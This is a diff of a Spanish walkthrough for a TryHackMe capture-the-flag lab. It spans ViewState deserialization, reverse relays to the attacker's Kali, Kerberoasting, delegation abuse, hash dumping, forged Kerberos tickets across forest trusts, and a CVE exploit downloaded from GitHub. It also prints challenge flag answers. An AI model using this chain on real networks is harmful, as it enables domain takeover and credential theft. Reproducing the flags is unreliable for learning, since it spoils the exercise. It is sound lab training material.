@@ -2,7 +2,7 @@
 
 Guía de [Side Quest 10: La Escalada del Monte Ransommit](https://tryhackme.com/room/sq10-the-scaling-of-mt-ransummit-3d4r), del Advent of Cyber 2026. 
 
-
+**Fuente y referencia:** este tutorial y los scripts auxiliares de `scripts/` se basan en la guía en portugués de [RenatoCDM - Side Quest 10: The Scaling of Mt. Ransommit](https://github.com/RenatoCDM/guias-tryhackme-ptbr-publico/blob/d4f59f33b532da70f326b6af90a19226e2f4949d/series/advent-of-cyber/advent-of-cyber-2026-sidequest/side-quest-10-the-scaling-of-mt-ransummit.md?plain=1#L4). La validación de los pasos, las adaptaciones al español y los detalles de ejecución y limpieza corresponden a la experiencia en esta instancia. El apartado sobre cómo unirse y desbloquear la sala con las banderas de las salas anteriores es aporte propio de este escrito y no estaba en la guía de referencia.
 
 La sala presenta una red con múltiples fronteras. Usa una Kali local conectada al perfil VPN proporcionado por la propia red. 
 La puerta de enlace VPN está fuera del alcance; concéntrate en enumerar los objetivos indicados por la sala. 
@@ -32,14 +32,14 @@ el cual es  'https://tryhackme.com/jr/sq10-the-scaling-of-mt-ransummit-3d4r'
 
 una vez entramos en este escenario indican que tenemos 2 días y una vpn personalizada, en mi caso , me ha dado problemas el cliente que usaba siempre de openvpn, tuve que actualizar y desde entonces 0 drama.
 
-Para este escrito será basado en una versión portuguesa de https://github.com/RenatoCDM/guias-tryhackme-ptbr-publico/blob/d4f59f33b532da70f326b6af90a19226e2f4949d/series/advent-of-cyber/advent-of-cyber-2026-sidequest/side-quest-10-the-scaling-of-mt-ransummit.md?plain=1#L4
-
-por mi lado , siempre soy de validar la información y compartir al menos lo que en mi parecer ha sido mi experiencia.
+Por mi parte, siempre valido la información y comparto lo que, en mi experiencia, funcionó.
 
 
 
 
 Herramientas usadas: `curl`, Python 3 con `requests`, Mono y `ysoserial.net`, OpenSSH, `socat`, Impacket, `hashcat`, `smbclient`, `proxychains4`, `gcore`, SQL Server y Group Policy. Mantén las claves SSH, tickets Kerberos, hashes y hives fuera del árbol del repositorio, en archivos locales `0600`.
+
+Los scripts auxiliares están en `scripts/` y se nombran como `faseNN_OO_descripcion`: `NN` corresponde a la sección del tutorial y `OO` al orden de uso dentro de esa fase (`fase14` es la limpieza del laboratorio). El índice con propósito, dependencias y reutilización está en [scripts/README.md](scripts/README.md). Al subir o ejecutar un script en los hosts, se conservan los nombres remotos originales indicados en cada comando; el prefijo `faseNN_OO_` es solo para ordenar el material del repositorio.
 
 ## 1. Preparar la red y localizar `stream-web`
 
@@ -77,14 +77,14 @@ Respuesta: `THM{th3_str34ns_publ1c_f4c3_7cb4a743}`
 
 El `machineKey` expuesto en `web.config` firma el ViewState de ASP.NET. La página de inicio proporciona `__VIEWSTATEGENERATOR` y `__EVENTVALIDATION`. La firma observada es HMAC-SHA1 sobre los bytes del objeto LosFormatter concatenados con el generador de cuatro bytes en orden *little-endian*. El ViewState enviado en el formulario es el Base64 del objeto seguido del MAC.
 
-Genera un payload LosFormatter con una herramienta de deserialización .NET, firmanlo con la `validationKey` de tu instancia y envía `__VIEWSTATE`, `__VIEWSTATEGENERATOR` y `__EVENTVALIDATION` a `POST /Default.aspx`. Primero usa un comando de verificación inofensivo, como `whoami`, y confirma el resultado antes de continuar. En la instancia analizada, el proceso se ejecutó como `iis apppool\cyphercreekstream`.
+Genera un payload LosFormatter con una herramienta de deserialización .NET, fírmalo con la `validationKey` de tu instancia y envía `__VIEWSTATE`, `__VIEWSTATEGENERATOR` y `__EVENTVALIDATION` a `POST /Default.aspx`. Primero usa un comando de verificación inofensivo, como `whoami`, y confirma el resultado antes de continuar. En la instancia analizada, el proceso se ejecutó como `iis apppool\cyphercreekstream`.
 
-El [script de ViewState](scripts/sq10_viewstate_exec.py) lee la clave de la instancia en cada llamada y recibe la dirección del objetivo y la ruta de `ysoserial.exe` por variables de entorno. No copies la clave, el token de servicio ni los archivos temporarios al repositorio. Una prueba inicial:
+El [script de ViewState](scripts/fase03_01_sq10_viewstate_exec.py) lee la clave de la instancia en cada llamada y recibe la dirección del objetivo y la ruta de `ysoserial.exe` por variables de entorno. No copies la clave, el token de servicio ni los archivos temporarios al repositorio. Una prueba inicial:
 
 ```bash
 export SQ10_STREAM_WEB='http://<IP_STREAM_WEB>'
 export SQ10_YSOSERIAL='<CAMINHO_YSOSERIAL_EXE>'
-python3 scripts/sq10_viewstate_exec.py 'whoami'
+python3 scripts/fase03_01_sq10_viewstate_exec.py 'whoami'
 ```
 
 El POST puede responder HTTP 500 incluso cuando la ejecución funcionó; confirma `OUTPUT=200` y el resultado de `whoami` obtenido por el endpoint de descarga.
@@ -108,16 +108,16 @@ Respuesta: `THM{m1dn1ght_d4ta_bus_br0ker_e5f80679}`
 
 ## 5. Cruzar la frontera hasta `creek-gw`
 
-El SSH del gateway es accesible desde `stream-web`, pero filtrado para Kali. Desde el control del servidor web, crea un relay TCP inverso del puerto SSH de `creek-gw` a un puerto local de Kali. El [cliente PowerShell](scripts/sq10_reverse_client.ps1) en `stream-web` abre una conexión hacia la IP VPN de Kali, otra hacia `creek-gw:22` y copia los flujos en ambas direcciones con `CopyToAsync`. El [servidor Python](scripts/sq10_reverse_server.py) en Kali empareja esa conexión inversa con un puerto SSH local. El [lanzador](scripts/sq10_reverse_launch.py) entrega el cliente por ViewState. Configura la IP de la interfaz VPN de Kali y las IPs descubiertas en esta instancia:
+El SSH del gateway es accesible desde `stream-web`, pero filtrado para Kali. Desde el control del servidor web, crea un relay TCP inverso del puerto SSH de `creek-gw` a un puerto local de Kali. El [cliente PowerShell](scripts/fase05_02_sq10_reverse_client.ps1) en `stream-web` abre una conexión hacia la IP VPN de Kali, otra hacia `creek-gw:22` y copia los flujos en ambas direcciones con `CopyToAsync`. El [servidor Python](scripts/fase05_01_sq10_reverse_server.py) en Kali empareja esa conexión inversa con un puerto SSH local. El [lanzador](scripts/fase05_03_sq10_reverse_launch.py) entrega el cliente por ViewState. Configura la IP de la interfaz VPN de Kali y las IPs descubiertas en esta instancia:
 
 ```bash
 export SQ10_VPN_IP='<IP_VPN_KALI>'
 export SQ10_STREAM_WEB_IP='<IP_STREAM_WEB>'
 export SQ10_REVERSE_PORT=45679
 export SQ10_LOCAL_PORT=2200
-python3 scripts/sq10_reverse_server.py
+python3 scripts/fase05_01_sq10_reverse_server.py
 # En otro terminal, con SQ10_STREAM_WEB y SQ10_YSOSERIAL ya definidos:
-python3 scripts/sq10_reverse_launch.py \
+python3 scripts/fase05_03_sq10_reverse_launch.py \
   --kali-vpn-ip "$SQ10_VPN_IP" --gateway-ip '<IP_CREEK_GW>' \
   --reverse-port "$SQ10_REVERSE_PORT"
 ```
@@ -173,7 +173,7 @@ El archivo `/etc/sssd/sssd.conf` del gateway revela una cuenta de servicio para 
 Reenvía Kerberos, LDAP y SMB de `DC-CREEK` por la sesión SSH del gateway. El puerto 445 local es necesario para la operación SAMR de Impacket; en este laboratorio, el EPM en el puerto 135 no estaba reenviado y requirió el ajuste descrito a continuación. Mantén los túneles en ejecución durante toda la etapa.
 
 ```bash
-ssh -fN -o ExitOnForwardFailure=yes -i <CHAVE_SVC_DATABUS> -p <PORTA_RELAY> \
+ssh -fN -o ExitOnForwardFailure=yes -i <CLAVE_SVC_DATABUS> -p <PUERTO_RELAY> \
   -L 127.0.0.1:88:<DC_CREEK>:88 \
   -L 127.0.0.1:389:<DC_CREEK>:389 \
   -L 127.0.0.1:2445:<DC_CREEK>:445 \
@@ -188,12 +188,12 @@ Solicita el ticket de servicio de `svc-bkpexec` y prueba la recuperación de la 
 
 ```bash
 umask 077
-sssd_pass=$(tr -d '\r\n' < <ARQUIVO_SENHA_SSSD_0600>)
+sssd_pass=$(tr -d '\r\n' < <ARCHIVO_CONTRASENA_SSSD_0600>)
 impacket-GetUserSPNs "CREEK.CYPHER.LOCAL/svc-sssd:$sssd_pass" \
   -dc-ip 127.0.0.1 -request-user svc-bkpexec -outputfile <TGS_HASH>
 unset sssd_pass
 hashcat -m 13100 -a 0 <TGS_HASH> <WORDLIST> \
-  --outfile-format=2 -o <ARQUIVO_SENHA>
+  --outfile-format=2 -o <ARCHIVO_CONTRASENA>
 ```
 
 Confirma que `ms-DS-MachineAccountQuota` permite crear una cuenta temporal y que el atributo `msDS-AllowedToActOnBehalfOfOtherIdentity` de `CREEK-FS$` está vacío antes de modificarlo. Crea una cuenta de computadora temporal, escribe en ella la delegación basada en recursos y solicita un ticket CIFS para `Administrator`.
@@ -201,12 +201,12 @@ Confirma que `ms-DS-MachineAccountQuota` permite crear una cuenta temporal y que
 ```bash
 umask 077
 openssl rand -base64 24 > ./sq10_machine_pass
-python3 scripts/sq10_addcomputer_samr.py \
+python3 scripts/fase07_01_sq10_addcomputer_samr.py \
   --domain CREEK.CYPHER.LOCAL --netbios CREEK --user svc-bkpexec \
-  --password-file <ARQUIVO_SENHA_BKPEXEC> \
+  --password-file <ARCHIVO_CONTRASENA_BKPEXEC> \
   --computer-name 'SQ10RB$' --computer-pass-file ./sq10_machine_pass \
   --dc-ip 127.0.0.1
-bkpexec_pass=$(cat <ARQUIVO_SENHA_BKPEXEC>)
+bkpexec_pass=$(cat <ARCHIVO_CONTRASENA_BKPEXEC>)
 machine_pass=$(cat ./sq10_machine_pass)
 impacket-rbcd "CREEK.CYPHER.LOCAL/svc-bkpexec:$bkpexec_pass" \
   -delegate-to 'CREEK-FS$' -delegate-from 'SQ10RB$' \
@@ -217,12 +217,12 @@ impacket-getST "CREEK.CYPHER.LOCAL/SQ10RB\$:$machine_pass" \
 unset bkpexec_pass machine_pass
 ```
 
-El [wrapper SAMR](scripts/sq10_addcomputer_samr.py) sustituye la consulta al EPM/135 por `ncacn_np:127.0.0.1[\pipe\samr]` y llama a `addcomputer.py` de Impacket vía `runpy`, leyendo las contraseñas de los dos archivos `0600`. En una ruta directa al controlador, el `impacket-addcomputer` normal también funciona. La expansión de las variables en los dos comandos siguientes evita escribir las contraseñas en el historial del shell; los procesos aún las reciben como argumentos durante la ejecución, así que usa solo la Kali de laboratorio.
+El [wrapper SAMR](scripts/fase07_01_sq10_addcomputer_samr.py) sustituye la consulta al EPM/135 por `ncacn_np:127.0.0.1[\pipe\samr]` y llama a `addcomputer.py` de Impacket vía `runpy`, leyendo las contraseñas de los dos archivos `0600`. En una ruta directa al controlador, el `impacket-addcomputer` normal también funciona. La expansión de las variables en los dos comandos siguientes evita escribir las contraseñas en el historial del shell; los procesos aún las reciben como argumentos durante la ejecución, así que usa solo la Kali de laboratorio.
 
 Abre un túnel separado hacia `creek-fs:445` por la misma cuenta del gateway, usando otro puerto local, y lee la flag en el perfil de Administrator con el ticket obtenido. Ese SSH consume otra conexión del relay inverso; si es necesario, inicia otro cliente en `stream-web`. Ajusta la ruta del caché según el directorio en que se ejecutó `getST`.
 
 ```bash
-ssh -fN -o ExitOnForwardFailure=yes -i <CHAVE_SVC_DATABUS> -p <PORTA_RELAY> \
+ssh -fN -o ExitOnForwardFailure=yes -i <CLAVE_SVC_DATABUS> -p <PUERTO_RELAY> \
   -L 127.0.0.1:1445:<IP_CREEK_FS>:445 svc-databus@127.0.0.1
 export KRB5CCNAME="$PWD/Administrator@cifs_creek-fs.creek.cypher.local@CREEK.CYPHER.LOCAL.ccache"
 smbclient --use-kerberos=required -p 1445 -I 127.0.0.1 \
@@ -257,7 +257,7 @@ impacket-secretsdump -system ./fs_SYSTEM.save -security ./fs_SECURITY.save LOCAL
 Guarda solo el NT hash de la entrada `$MACHINE.ACC` de `CREEK-FS$` en un archivo local `0600`. Después de extraerlo, elimina las copias `SYSTEM.save` y `SECURITY.save` del servidor de archivos. La autenticación SMB como cuenta de máquina con este hash permitió usar el recurso administrativo de `DC-CREEK`. En el archivo de autenticación de Samba, usa `username = CREEK-FS$`, `domain = CREEK` y `password = <NT_HASH>`, con permiso `0600`.
 
 ```bash
-smbclient --pw-nt-hash -A <AUTH_FILE_0600> -p <PORTA_SMB_DC_CREEK> \
+smbclient --pw-nt-hash -A <AUTH_FILE_0600> -p <PUERTO_SMB_DC_CREEK> \
   -I 127.0.0.1 '//dc-creek.creek.cypher.local/C$' \
   -c 'backup on; get Users/Administrator/Desktop/flag.txt ./flag-dc-creek.txt'
 ```
@@ -275,7 +275,7 @@ impacket-reg -hashes ':<NT_HASH_CREEK_FS>' -target-ip 127.0.0.1 \
   'creek.cypher.local/CREEK-FS$@dc-creek.creek.cypher.local' \
   save -keyName 'HKLM\SYSTEM' -o 'C:\Windows\Temp'
 # Repite con HKLM\SECURITY.
-smbclient --pw-nt-hash -A <AUTH_CREEK_FS_0600> -p <PORTA_SMB_DC_CREEK> \
+smbclient --pw-nt-hash -A <AUTH_CREEK_FS_0600> -p <PUERTO_SMB_DC_CREEK> \
   -I 127.0.0.1 '//dc-creek.creek.cypher.local/C$' \
   -c 'backup on; get Windows/Temp/SYSTEM.save ./dc_SYSTEM.save; get Windows/Temp/SECURITY.save ./dc_SECURITY.save'
 impacket-secretsdump -system ./dc_SYSTEM.save -security ./dc_SECURITY.save LOCAL
@@ -284,7 +284,7 @@ impacket-secretsdump -system ./dc_SYSTEM.save -security ./dc_SECURITY.save LOCAL
 La entrada `$MACHINE.ACC` ahora corresponde a `DC-CREEK$`. Guarda solo su NT hash en archivo restringido y borra las exportaciones del controlador. Una cuenta de controlador puede consultar los secretos del propio dominio por el protocolo DRSUAPI. Como ese RPC usa el puerto 135 y un puerto dinámico, crea un SOCKS por SSH del gateway y configura `proxychains4`:
 
 ```bash
-ssh -fN -o ExitOnForwardFailure=yes -i <CHAVE_SVC_DATABUS> -p <PORTA_RELAY> \
+ssh -fN -o ExitOnForwardFailure=yes -i <CLAVE_SVC_DATABUS> -p <PUERTO_RELAY> \
   -D 127.0.0.1:1082 svc-databus@127.0.0.1
 ```
 
@@ -309,21 +309,21 @@ Con el hash de `krbtgt`, un ticket temporal de Administrator del dominio hijo ta
 
 ## 10. Cruzar la confianza entre hijo y padre
 
-El dominio hijo `creek.cypher.local` confía en `cypher.local` dentro del mismo bosque. Descubre los SIDs de ambos dominios en tu instancia; el RID `519` en el dominio padre identifica `Enterprise Admins`. Con el hash de `krbtgt` del hijo, el [script de ticket](scripts/sq10_forge_ticket.py) crea un TGT temporal de Administrator del hijo con el SID adicional del grupo del padre. El script lee el hash de un archivo `0600` y no lo imprime.
+El dominio hijo `creek.cypher.local` confía en `cypher.local` dentro del mismo bosque. Descubre los SIDs de ambos dominios en tu instancia; el RID `519` en el dominio padre identifica `Enterprise Admins`. Con el hash de `krbtgt` del hijo, el [script de ticket](scripts/fase10_01_sq10_forge_ticket.py) crea un TGT temporal de Administrator del hijo con el SID adicional del grupo del padre. El script lee el hash de un archivo `0600` y no lo imprime.
 
 ```bash
-python3 scripts/sq10_forge_ticket.py \
-  --krbtgt-hash-file <ARQUIVO_HASH_KRBTGT_FILHO> \
+python3 scripts/fase10_01_sq10_forge_ticket.py \
+  --krbtgt-hash-file <ARCHIVO_HASH_KRBTGT_HIJO> \
   --child-sid '<SID_DOMINIO_FILHO>' --parent-sid '<SID_DOMINIO_PAI>' \
   --child-domain creek.cypher.local --output-dir ./tickets
 export KRB5CCNAME="$PWD/tickets/Administrator.ccache"
 ```
 
-Reenvía por el SOCKS los puertos necesarios de los controladores hijo y padre. En Kali, configura `proxychains4` con `socks5 127.0.0.1 1082` y usa el [wrapper DNS](scripts/sq10_dns_wrapper.py) para mapear los nombres de ambos dominios a las IPs internas solo en el proceso de Impacket. El mapa de la instancia analizada usó el dominio hijo y su DC en `.30` y el padre y su DC en `.31`; rehaz el descubrimiento. Solicita el ticket CIFS del controlador padre vía referral Kerberos:
+Reenvía por el SOCKS los puertos necesarios de los controladores hijo y padre. En Kali, configura `proxychains4` con `socks5 127.0.0.1 1082` y usa el [wrapper DNS](scripts/fase10_02_sq10_dns_wrapper.py) para mapear los nombres de ambos dominios a las IPs internas solo en el proceso de Impacket. El mapa de la instancia analizada usó el dominio hijo y su DC en `.30` y el padre y su DC en `.31`; rehaz el descubrimiento. Solicita el ticket CIFS del controlador padre vía referral Kerberos:
 
 ```bash
 export SQ10_DNS_MAP='creek.cypher.local=<IP_DC_CREEK>,dc-creek.creek.cypher.local=<IP_DC_CREEK>,cypher.local=<IP_DC_CYPHER>,dc-cypher.cypher.local=<IP_DC_CYPHER>'
-proxychains4 -q -f <PROXYCHAINS_CONFIG> python3 scripts/sq10_dns_wrapper.py \
+proxychains4 -q -f <PROXYCHAINS_CONFIG> python3 scripts/fase10_02_sq10_dns_wrapper.py \
   /usr/share/doc/python3-impacket/examples/getST.py -k -no-pass \
   -spn cifs/DC-CYPHER.cypher.local creek.cypher.local/Administrator
 ```
@@ -336,18 +336,18 @@ Para solicitar tickets en el bosque `RANSOMMIT`, obtén antes un **TGT nativo de
 umask 077
 export KRB5CCNAME='<CACHE_CIFS_DC_CYPHER>'
 proxychains4 -q -f <PROXYCHAINS_GATEWAY_1082> \
-  python3 scripts/sq10_dns_wrapper.py \
+  python3 scripts/fase10_02_sq10_dns_wrapper.py \
   /usr/share/doc/python3-impacket/examples/secretsdump.py \
   -k -no-pass -dc-ip <IP_DC_CYPHER> -target-ip <IP_DC_CYPHER> \
   -just-dc-user 'CYPHER\krbtgt' -just-dc-ntlm \
-  -outputfile <PREFIXO_PRIVADO> \
+  -outputfile <PREFIJO_PRIVADO> \
   'creek.cypher.local/Administrator@DC-CYPHER.cypher.local'
 ```
 
 Extrae solo el NT hash de `krbtgt` del archivo creado y genera el TGT nativo con el SID del dominio padre ya identificado. Hazlo en una carpeta `0700` y no imprimes el hash:
 
 ```bash
-parent_hash=$(cat <ARQUIVO_HASH_KRBTGT_PAI_0600>)
+parent_hash=$(cat <ARCHIVO_HASH_KRBTGT_PADRE_0600>)
 impacket-ticketer -nthash "$parent_hash" -domain-sid '<SID_DOMINIO_PAI>' \
   -domain cypher.local Administrator
 unset parent_hash
@@ -361,18 +361,18 @@ Respuesta: `THM{3xtras1ds_1ntr4_f0r3st_eebcfb59}`
 
 El `DC-CYPHER` tiene una confianza de bosque bidireccional con `ransommit.summit`. El controlador final `SUMMIT-DC` era alcanzable **desde DC-CYPHER**, pero no desde Kali ni desde `creek-gw`. La confianza permitió consultar LDAP y `SYSVOL` de SUMMIT usando la identidad del controlador padre, pero no dio acceso a `C$`. Los grupos administrativos de SUMMIT no contenían miembros del bosque CYPHER; por lo tanto, era necesario encontrar un permiso o credencial propio del bosque final.
 
-Los puertos altos abiertos temporalmente por `netsh interface portproxy` en `DC-CYPHER` no atravesaron la ACL entre capas y fueron eliminados junto con la regla de firewall. El puerto 80 libre también quedó bloqueado. Para permitir herramientas de Kali sin alterar los servicios de red existentes, creamos un relay sobre un **canal con nombre SMB** en el recurso `IPC$` ya accesible desde `DC-CYPHER`. El [servidor PowerShell](scripts/sq10_pipe_bridge_parent.ps1) temporal en el controlador vincula cada conexión del canal a un destino permitido en la subred interna; el [cliente Python](scripts/sq10_pipe_bridge_kali.py) autenticado por Kerberos en `IPC$` expone SOCKS local en Kali. La prueba confirmó conexiones Kali → `SUMMIT-DC` en los puertos 88, 389 y 445.
+Los puertos altos abiertos temporalmente por `netsh interface portproxy` en `DC-CYPHER` no atravesaron la ACL entre capas y fueron eliminados junto con la regla de firewall. El puerto 80 libre también quedó bloqueado. Para permitir herramientas de Kali sin alterar los servicios de red existentes, creamos un relay sobre un **canal con nombre SMB** en el recurso `IPC$` ya accesible desde `DC-CYPHER`. El [servidor PowerShell](scripts/fase11_02_sq10_pipe_bridge_parent.ps1) temporal en el controlador vincula cada conexión del canal a un destino permitido en la subred interna; el [cliente Python](scripts/fase11_03_sq10_pipe_bridge_kali.py) autenticado por Kerberos en `IPC$` expone SOCKS local en Kali. La prueba confirmó conexiones Kali → `SUMMIT-DC` en los puertos 88, 389 y 445.
 
-Los scripts públicos del puente reciben el nombre del canal, el CIDR permitido y la dirección del pivote como parámetros. Confirma esos valores en tu instancia antes de usarlos. El [uploader SMB](scripts/sq10_pipe_bridge_upload.py) envía el [servidor PowerShell](scripts/sq10_pipe_bridge_parent.ps1) al controlador. Una secuencia reproducible es:
+Los scripts públicos del puente reciben el nombre del canal, el CIDR permitido y la dirección del pivote como parámetros. Confirma esos valores en tu instancia antes de usarlos. El [uploader SMB](scripts/fase11_01_sq10_pipe_bridge_upload.py) envía el [servidor PowerShell](scripts/fase11_02_sq10_pipe_bridge_parent.ps1) al controlador. Una secuencia reproducible es:
 
 ```bash
 # Kali: usa el ticket CIFS de DC-CYPHER y el SOCKS externo 1082 del gateway.
 export KRB5CCNAME='<CACHE_CIFS_DC_CYPHER>'
 proxychains4 -q -f <PROXYCHAINS_GATEWAY_1082> \
-  python3 scripts/sq10_pipe_bridge_upload.py \
+  python3 scripts/fase11_01_sq10_pipe_bridge_upload.py \
   --parent-ip '<IP_DC_CYPHER>' --parent-name 'DC-CYPHER.cypher.local' \
   --username Administrator --domain CREEK.CYPHER.LOCAL \
-  --source scripts/sq10_pipe_bridge_parent.ps1 \
+  --source scripts/fase11_02_sq10_pipe_bridge_parent.ps1 \
   --remote-path 'Temp\sq10_pipe_bridge_parent.ps1'
 ```
 
@@ -388,7 +388,7 @@ $bridge.Id
 # Kali: usa el mismo nombre de canal y pivote configurados en el servidor.
 export KRB5CCNAME='<CACHE_CIFS_DC_CYPHER>'
 proxychains4 -q -f <PROXYCHAINS_GATEWAY_1082> \
-  python3 scripts/sq10_pipe_bridge_kali.py \
+  python3 scripts/fase11_03_sq10_pipe_bridge_kali.py \
   --parent-ip '<IP_DC_CYPHER>' --parent-name 'DC-CYPHER.cypher.local' \
   --username Administrator --domain CREEK.CYPHER.LOCAL \
   --pipe-name SQ10BRIDGE --socks 1083
@@ -415,7 +415,7 @@ Por LDAP de SUMMIT, enumera computadoras, cuentas con SPN, grupos y sus miembros
 ```bash
 export SQ10_DNS_MAP="$SQ10_DNS_MAP,ransommit.summit=<IP_SUMMIT_DC>,summit-dc.ransommit.summit=<IP_SUMMIT_DC>"
 proxychains4 -q -f <PROXYCHAINS_SUMMIT_1083> \
-  python3 scripts/sq10_dns_wrapper.py \
+  python3 scripts/fase10_02_sq10_dns_wrapper.py \
   /usr/share/doc/python3-impacket/examples/GetUserSPNs.py \
   -k -no-pass -target-domain ransommit.summit \
   -dc-ip <IP_SUMMIT_DC> -dc-host SUMMIT-DC.ransommit.summit \
@@ -437,7 +437,7 @@ for root in roots:
 PY
 hashcat -m 13100 -a 0 --potfile-disable --outfile-format=2 \
   <TGS_SQLSUMMIT_0600> /tmp/sq10_summit_candidates.txt \
-  -o <ARQUIVO_SENHA_SQLSUMMIT_0600>
+  -o <ARCHIVO_CONTRASENA_SQLSUMMIT_0600>
 ```
 
 Si el primer rango no recupera la contraseña, amplía `range(2019, 2031)` a `range(10000)` y ejecuta la prueba offline de nuevo. No uses la lista como spray contra servicios.
@@ -450,7 +450,7 @@ El controlador `SUMMIT-DC` aloja la CA `Ransommit-Summit-RootCA`. La enumeració
 
 La CA pudo retornar a `DC-CYPHER`, pero no a Kali por la VPN. Por eso, el listener temporario de la prueba de concepto corrió **en el controlador padre**, con los puertos TCP 445 y 389 libres durante una ventana corta. Este paso interrumpe servicios centrales del controlador por algunos segundos. Usa los scripts `SQ10-Recover-ParentDC.ps1`, `SQ10-Run-Parent-PoC.ps1`, `SQ10-Arm-Parent-PoC.ps1` y `SQ10-Parent-Setup.ps1` del material de esta sala: registran el estado original, arman una tarea de recuperación independiente, ejecutan la prueba de concepto una vez y restauran los servicios incluso si la prueba falla. Verifica el estado y el log de recuperación antes de continuar. No ejecutes el listener manualmente sin la recuperación armada.
 
-Monta en Kali un bundle Windows x64 con el Python 3.11.9 embebido, las dependencias en wheels para CPython 3.11/Windows y la [prueba de concepto original](https://github.com/aniqfakhrul/CVE-2026-54121/blob/main/certighost.py). El [wrapper parametrizado](scripts/sq10_certighost_run_windows.py) debe estar en la raíz del ZIP con el nombre `run_windows.py`. Una receta para generar el layout esperado por los scripts de esta sala:
+Monta en Kali un bundle Windows x64 con el Python 3.11.9 embebido, las dependencias en wheels para CPython 3.11/Windows y la [prueba de concepto original](https://github.com/aniqfakhrul/CVE-2026-54121/blob/main/certighost.py). El [wrapper parametrizado](scripts/fase12_01_sq10_certighost_run_windows.py) debe estar en la raíz del ZIP con el nombre `run_windows.py`. Una receta para generar el layout esperado por los scripts de esta sala:
 
 ```bash
 mkdir -p sq10-bundle/runtime/vendor sq10-bundle/wheels
@@ -481,7 +481,7 @@ assert (root / 'impacket.whl').is_file()
 PY
 curl -fsSLo sq10-bundle/runtime/certighost.py \
   'https://raw.githubusercontent.com/aniqfakhrul/CVE-2026-54121/main/certighost.py'
-cp scripts/sq10_certighost_run_windows.py sq10-bundle/runtime/run_windows.py
+cp scripts/fase12_01_sq10_certighost_run_windows.py sq10-bundle/runtime/run_windows.py
 (cd sq10-bundle/runtime && zip -qr ../sq10-certighost-win64.zip .)
 sha256sum sq10-bundle/sq10-certighost-win64.zip
 ```
@@ -490,8 +490,8 @@ Confirma que el ZIP contiene `python.exe`, `python311._pth`, `impacket.whl`, `ve
 
 ```json
 {
-  "service_password": "<SENHA_PRIVADA_SQLSUMMIT>",
-  "machine_password": "<SENHA_PRIVADA_MAQUINA>",
+  "service_password": "<CONTRASENA_PRIVADA_SQLSUMMIT>",
+  "machine_password": "<CONTRASENA_PRIVADA_MAQUINA>",
   "domain": "ransommit.summit",
   "username": "svc_sqlsummit",
   "dc_ip": "<IP_SUMMIT_DC>",
@@ -506,38 +506,38 @@ Confirma que el ZIP contiene `python.exe`, `python311._pth`, `impacket.whl`, `ve
 El runner usa estos parámetros para el PoC, llenados por el JSON privado:
 
 ```text
--d ransommit.summit -u svc_sqlsummit -p <SENHA_PRIVADA> \
+-d ransommit.summit -u svc_sqlsummit -p <CONTRASENA_PRIVADA> \
   --dc-ip <IP_SUMMIT_DC> --ca-ip <IP_SUMMIT_DC> \
   --ca Ransommit-Summit-RootCA --listener <IP_DC_CYPHER> \
   --target-san 'SUMMIT-DC$' --template Machine \
-  --computer-name 'SQ10SUM$' --computer-pass <SENHA_MAQUINA_PRIVADA> \
+  --computer-name 'SQ10SUM$' --computer-pass <CONTRASENA_MAQUINA_PRIVADA> \
   --use-ldap
 ```
 
 Antes de disparar la tarea `SQ10-Parent-PoC`, verifica que los scripts de recuperación y ejecución estén en el directorio esperado y que la cuenta de computadora temporaria exista. Después de ejecutar `SQ10-Parent-Setup.ps1 -ZipSha256 <SHA256>`, arma la tarea con `SQ10-Arm-Parent-PoC.ps1 -ListenerIp <IP_DC_CYPHER>`. La tarea debe ejecutarse como SYSTEM. El runner guarda el baseline de los servicios y arma el watchdog; después coloca `LanmanServer` temporalmente en `Disabled` para impedir que un gatillo reocupe el puerto 445, detiene `LanmanServer`, `srv2`, `srvnet` y `NTDS`, confirma 445/389 libres, ejecuta el PoC y llama a la recuperación en el bloque `finally`. La recuperación devuelve el modo de inicio y el estado originales, elimina el watchdog y registra el resultado en `recovery.log`. El log del PoC debe indicar éxito y los archivos `summit-dc.pfx` y `summit-dc.ccache` deben existir en `poc-output`. Si 445 vuelve a quedar ocupado, revisa la configuración de inicio de `LanmanServer` antes de repetir: solo detener el servicio no bastó en esta instancia.
 
-Trae **solo** el `.pfx`, el `.ccache` y los logs necesarios a Kali vía SMB con el ticket CIFS del controlador padre. El [script de transferencia](scripts/sq10_parent_transfer.py) acepta `download`, ruta relativa al recurso y ruta local; usa `--share C$` para `ProgramData/.../poc-output` e informa los argumentos `--parent-ip`, `--parent-name`, `--username` y `--domain`. El destino local recibe permiso `0600`. Nunca publiques estos archivos ni su contenido.
+Trae **solo** el `.pfx`, el `.ccache` y los logs necesarios a Kali vía SMB con el ticket CIFS del controlador padre. El [script de transferencia](scripts/fase12_02_sq10_parent_transfer.py) acepta `download`, ruta relativa al recurso y ruta local; usa `--share C$` para `ProgramData/.../poc-output` e informa los argumentos `--parent-ip`, `--parent-name`, `--username` y `--domain`. El destino local recibe permiso `0600`. Nunca publiques estos archivos ni su contenido.
 
-Con `KRB5CCNAME` apuntando al caché `summit-dc.ccache`, la identidad `SUMMIT-DC$` permitió un DCSync puntual de `RANSOMMIT\Administrator` en el propio SUMMIT. El [helper de DCSync](scripts/sq10_summit_dcsync_admin.py) recibe `--cache`, `--dc-ip`, `--dc-name`, `--domain`, `--dc-machine-account`, `--output-hash-file` y `--log-file`, y graba el NT hash sin imprimirlo. Usa el hash para autenticarte en `C$` de SUMMIT-DC por el [helper SMB](scripts/sq10_summit_transfer.py), que requiere los detalles del DC y `--nt-hash-file`. La respuesta de esta etapa estaba en el Escritorio de Administrator; el mismo directorio contenía `memo-from-the-managing-partner.txt`, que explica la etapa final: la clave de la cartera se separó por Shamir en cinco partes, de las cuales tres bastan. No publiques la respuesta completa ni el hash en la guía.
+Con `KRB5CCNAME` apuntando al caché `summit-dc.ccache`, la identidad `SUMMIT-DC$` permitió un DCSync puntual de `RANSOMMIT\Administrator` en el propio SUMMIT. El [helper de DCSync](scripts/fase12_03_sq10_summit_dcsync_admin.py) recibe `--cache`, `--dc-ip`, `--dc-name`, `--domain`, `--dc-machine-account`, `--output-hash-file` y `--log-file`, y graba el NT hash sin imprimirlo. Usa el hash para autenticarte en `C$` de SUMMIT-DC por el [helper SMB](scripts/fase12_04_sq10_summit_transfer.py), que requiere los detalles del DC y `--nt-hash-file`. La respuesta de esta etapa estaba en el Escritorio de Administrator; el mismo directorio contenía `memo-from-the-managing-partner.txt`, que explica la etapa final: la clave de la cartera se separó por Shamir en cinco partes, de las cuales tres bastan. No publiques la respuesta completa ni el hash en la guía.
 
 ```bash
 umask 077
 export KRB5CCNAME='<CACHE_PRIVADO_SUMMIT_DC>'
